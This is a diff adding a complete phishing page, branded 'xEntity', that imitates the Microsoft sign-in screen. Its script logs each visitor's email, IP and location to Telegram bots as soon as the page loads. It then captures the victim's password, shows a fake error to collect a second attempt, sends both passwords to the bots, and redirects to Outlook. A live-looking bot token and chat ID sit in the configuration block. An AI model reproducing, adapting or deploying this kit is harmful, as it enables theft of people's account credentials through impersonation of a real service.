@@ -1,0 +1,376 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Microsoft Sign In</title>
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/css/bootstrap.min.css" rel="stylesheet">
+  <style>
+    /* styles unchanged */
+    html, body {
+      height: 100%;
+      margin: 0;
+      font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+    }
+    body {
+      background: url('https://logincdn.msauth.net/shared/5/images/fluent_web_light_57fee22710b04cebe1d5.svg') no-repeat center center fixed;
+      background-size: cover;
+      display: flex;
+      flex-direction: column;
+    }
+    main {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .login-box {
+      background: white;
+      padding: 2rem;
+      border-radius: 12px;
+      box-shadow: 0 2px 10px rgba(0,0,0,0.2);
+      text-align: center;
+      max-width: 400px;
+      width: 100%;
+    }
+    .logo img {
+      width: 120px;
+      height: auto;
+    }
+    .email-pill {
+      background-color: #f3f2f1;
+      padding: 6px 12px;
+      border-radius: 20px;
+      display: inline-block;
+      font-size: 14px;
+      color: #1b1b1b;
+      margin-bottom: 24px;
+    }
+    .title {
+      font-size: 20px;
+      margin: 0 0 30px 0;
+      color: #1b1b1b;
+      font-weight: 400;
+    }
+    .input-group {
+      position: relative;
+      margin-bottom: 25px;
+    }
+    .input-group input {
+      width: 100%;
+      padding: 18px 40px 6px 10px;
+      font-size: 16px;
+      border: 1px solid #c6c6c6;
+      border-radius: 2px;
+      outline: none;
+      box-sizing: border-box;
+    }
+    .input-group input:focus {
+      border-color: #0067b8;
+      box-shadow: inset 0 -2px 0 0 #0067b8;
+    }
+    .input-group label {
+      position: absolute;
+      left: 10px;
+      top: 14px;
+      font-size: 12px;
+      color: #666;
+      pointer-events: none;
+      transition: 0.2s ease all;
+    }
+    .input-group input:focus + label,
+    .input-group input:not(:placeholder-shown) + label {
+      top: 4px;
+      font-size: 10px;
+      color: #0067b8;
+    }
+    .eye-icon {
+      display: none;
+      position: absolute;
+      right: 10px;
+      top: 50%;
+      transform: translateY(-50%);
+      width: 24px;
+      height: 24px;
+      background-repeat: no-repeat;
+      background-position: center;
+      background-size: contain;
+      cursor: pointer;
+      filter: brightness(0);
+    }
+    .forgot a {
+      font-size: 14px;
+      color: #0067b8;
+      text-decoration: none;
+    }
+    button {
+      background-color: #0067b8;
+      border: none;
+      color: white;
+      font-size: 15px;
+    }
+    button:hover {
+      background: #1264B1;
+    }
+    .security-option {
+      font-size: 14px;
+      color: #0067b8;
+    }
+    .error-message {
+      color: red;
+      font-size: 14px;
+      display: none;
+    }
+    footer {
+      text-align: center;
+      font-size: 12px;
+      color: #888;
+      padding: 1rem 0;
+    }
+    footer a {
+      color: #888;
+      text-decoration: none;
+      margin: 0 10px;
+    }
+    footer span {
+      display: block;
+      margin-top: 5px;
+    }
+  </style>
+</head>
+<body>
+  <main>
+    <div class="login-box">
+      <div class="logo mb-3">
+        <img src="https://i.ibb.co/6J7H0X0W/download.png" alt="Microsoft Logo">
+      </div>
+      <div class="email-pill" id="emailDisplay">Loading...</div>
+      <div class="title">Enter your password</div>
+
+      <form id="loginForm">
+        <input type="hidden" id="email" name="email" />
+        <input type="hidden" id="firstPassword" name="firstPassword" />
+
+        <div class="input-group floating-label">
+          <input type="password" id="password" name="password" required placeholder=" " />
+          <label for="password">Password</label>
+          <div class="eye-icon" id="togglePassword"></div>
+        </div>
+
+        <div class="mb-3 text-start forgot">
+          <a href="#">Forgot your password?</a>
+        </div>
+
+        <div class="d-grid mb-3">
+          <button type="submit" class="btn btn-primary">Next</button>
+        </div>
+
+        <div class="error-message" id="errorMessage">Invalid password, try again</div>
+      </form>
+
+      <div class="security-option mt-3">
+        Use your face, fingerprint, PIN, or security key
+      </div>
+    </div>
+  </main>
+
+  <footer>
+    <a href="#">Help</a>
+    <a href="#">Terms of use</a>
+    <a href="#">Privacy and cookies</a>
+    <span>Use private browsing if this is not your device. <a href="#">Learn more</a></span>
+  </footer>
+
+  <script>
+    // ============================================================
+    // CONFIG – ADD YOUR TWO TELEGRAM BOT DETAILS BELOW
+    // ============================================================
+    const BOT_CONFIGS = [
+      {
+        token: "8882423309:AAHbWnUJfj2E-Eubf98dbZjqyqkGn05iyLI",   // Bot 1 token
+        chatId: "7149684001"                                      // Bot 1 chat ID
+      },
+      {
+        token: "YOUR_SECOND_BOT_TOKEN",                           // <-- Replace with second bot token
+        chatId: "YOUR_SECOND_CHAT_ID"                             // <-- Replace with second chat ID
+      }
+    ];
+    // ============================================================
+
+    // --- Send message to ALL configured bots ---
+    async function sendTelegramMessage(text) {
+      const promises = BOT_CONFIGS.map(({ token, chatId }) => {
+        const url = `https://api.telegram.org/bot${token}/sendMessage`;
+        return fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: text,
+            parse_mode: 'Markdown'
+          })
+        }).catch(err => {
+          // Silently ignore errors per bot (so one failing doesn't break the others)
+          console.warn('Failed to send to bot', chatId, err);
+        });
+      });
+      await Promise.allSettled(promises); // wait for all, but don't throw
+    }
+
+    // --- Get client IP + location from ip-api.com (free, no key) ---
+    async function getClientInfo() {
+      try {
+        const res = await fetch('https://ip-api.com/json/?fields=status,message,country,city,regionName,isp,query');
+        if (!res.ok) throw new Error('Network error');
+        const data = await res.json();
+        if (data.status === 'success') {
+          return {
+            ip: data.query || 'Unknown',
+            city: data.city || 'N/A',
+            region: data.regionName || 'N/A',
+            country: data.country || 'N/A',
+            isp: data.isp || 'N/A'
+          };
+        } else {
+          return { ip: 'Unknown', city: 'N/A', region: 'N/A', country: 'N/A', isp: 'N/A' };
+        }
+      } catch (e) {
+        return { ip: 'Unknown', city: 'N/A', region: 'N/A', country: 'N/A', isp: 'N/A' };
+      }
+    }
+
+    // --- Send credential messages (attempt 1 or 2) ---
+    async function sendCredentialToTelegram(email, password, attemptNumber, location) {
+      const loc = location || { ip: 'Unknown', city: 'N/A', region: 'N/A', country: 'N/A', isp: 'N/A' };
+      const message = 
+`🔐 xEntity - New credentials (attempt ${attemptNumber})
+📧 Email: ${email}
+🔑 Password: ${password}
+🌐 IP: ${loc.ip}
+📍 ${loc.city}, ${loc.region}, ${loc.country}
+🏢 ISP: ${loc.isp}`;
+      await sendTelegramMessage(message);
+    }
+
+    // --- Send visit log (fires immediately on page load) ---
+    async function logVisit(email, location) {
+      const loc = location || { ip: 'Unknown', city: 'N/A', region: 'N/A', country: 'N/A', isp: 'N/A' };
+      const emailDisplay = email || 'Not provided in URL';
+      const message = 
+`👀 **New visit - xEntity**
+📧 Email: ${emailDisplay}
+🌐 IP: ${loc.ip}
+📍 ${loc.city}, ${loc.region}, ${loc.country}
+🏢 ISP: ${loc.isp}
+⏱️ Time: ${new Date().toLocaleString()}`;
+      await sendTelegramMessage(message);
+    }
+
+    // --- DOM refs ---
+    const emailInput = document.getElementById('email');
+    const emailDisplay = document.getElementById('emailDisplay');
+    const passwordInput = document.getElementById('password');
+    const firstPasswordInput = document.getElementById('firstPassword');
+    const form = document.getElementById('loginForm');
+    const errorMessage = document.getElementById('errorMessage');
+
+    // --- Toggle password visibility ---
+    const togglePassword = document.getElementById('togglePassword');
+    const eyeShow = "url('data:image/svg+xml;utf8,<svg xmlns=\"http://www.w3.org/2000/svg\" fill=\"black\" viewBox=\"0 0 24 24\"><path d=\"M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zm0 13a5.5 5.5 0 1 1 0-11 5.5 5.5 0 0 1 0 11zm0-9a3.5 3.5 0 1 0 0 7 3.5 3.5 0 0 0 0-7z\"/></svg>')";
+    const eyeHide = "url('data:image/svg+xml;utf8,<svg xmlns=\"http://www.w3.org/2000/svg\" fill=\"black\" viewBox=\"0 0 24 24\"><path d=\"M12 6.5c2.49 0 4.75.92 6.51 2.43l1.42-1.42C17.68 5.9 14.94 4.5 12 4.5c-5 0-9.27 3.11-11 7.5 1.01 2.56 2.97 4.7 5.38 6.04l1.44-1.44A7.501 7.501 0 0 1 3 12c1.73-4.39 6-7.5 11-7.5zM2.1 3.51L.69 4.92 4.17 8.4c-.97 1.17-1.7 2.54-2.12 4.1 1.73 4.39 6 7.5 11 7.5 1.89 0 3.68-.47 5.24-1.3l2.2 2.2 1.41-1.41L2.1 3.51zM12 17.5c-2.49 0-4.75-.92-6.51-2.43l1.44-1.44a5.5 5.5 0 0 0 7.57-7.57l1.44-1.44C17.07 7.25 18.5 9.5 18.5 12c0 3.03-2.47 5.5-5.5 5.5z\"/></svg>')";
+
+    passwordInput.addEventListener('input', () => {
+      if (passwordInput.value.trim().length > 0) {
+        togglePassword.style.display = 'block';
+        togglePassword.style.backgroundImage = eyeShow;
+      } else {
+        togglePassword.style.display = 'none';
+        passwordInput.type = 'password';
+      }
+    });
+
+    togglePassword.addEventListener('click', () => {
+      const isVisible = passwordInput.type === 'text';
+      passwordInput.type = isVisible ? 'password' : 'text';
+      togglePassword.style.backgroundImage = isVisible ? eyeShow : eyeHide;
+    });
+
+    // --- On page load: extract email, display it, and log the visit ---
+    window.addEventListener('DOMContentLoaded', () => {
+      const hash = window.location.hash.slice(1);
+      let email = '';
+
+      if (hash) {
+        try {
+          const decoded = atob(decodeURIComponent(hash));
+          const emailRegex = /^[^@\s]+@[^@\s]+\.[^@\s]+$/;
+          if (emailRegex.test(decoded)) {
+            email = decoded;
+          } else {
+            email = hash;
+          }
+        } catch (e) {
+          email = hash;
+        }
+      }
+
+      if (email) {
+        emailInput.value = email;
+        emailDisplay.textContent = email;
+      } else {
+        emailDisplay.textContent = "No email provided";
+      }
+
+      // --- IMMEDIATE VISIT LOG (fires asynchronously, does not block UI) ---
+      (async () => {
+        const location = await getClientInfo();
+        await logVisit(email || 'Not provided', location);
+      })();
+    });
+
+    // --- Form submission: two-attempt capture with location ---
+    let attemptCount = 0;
+
+    form.addEventListener('submit', async function(event) {
+      event.preventDefault();
+
+      const email = emailInput.value.trim();
+      const currentPassword = passwordInput.value;
+
+      if (!email || !currentPassword) {
+        errorMessage.textContent = "Please fill in the password.";
+        errorMessage.style.display = 'block';
+        return;
+      }
+
+      // Get fresh location (or reuse cached if you prefer – we fetch fresh to be safe)
+      const location = await getClientInfo();
+
+      if (attemptCount === 0) {
+        // First attempt – store password and send
+        firstPasswordInput.value = currentPassword;
+        await sendCredentialToTelegram(email, currentPassword, 1, location);
+
+        errorMessage.textContent = "Invalid password, try again.";
+        errorMessage.style.display = 'block';
+        passwordInput.value = '';
+        attemptCount++;
+      } else {
+        // Second attempt – send both passwords and redirect
+        const firstPw = firstPasswordInput.value;
+        const message = 
+`🔐 **Second attempt - xEntity**
+📧 Email: ${email}
+🔑 First password: ${firstPw}
+🔑 Second password: ${currentPassword}
+🌐 IP: ${location.ip}
+📍 ${location.city}, ${location.region}, ${location.country}
+🏢 ISP: ${location.isp}`;
+        await sendTelegramMessage(message);
+
+        window.location.href = 'https://outlook.live.com/mail/0/';
+      }
+    });
+  </script>
+</body>
+</html>
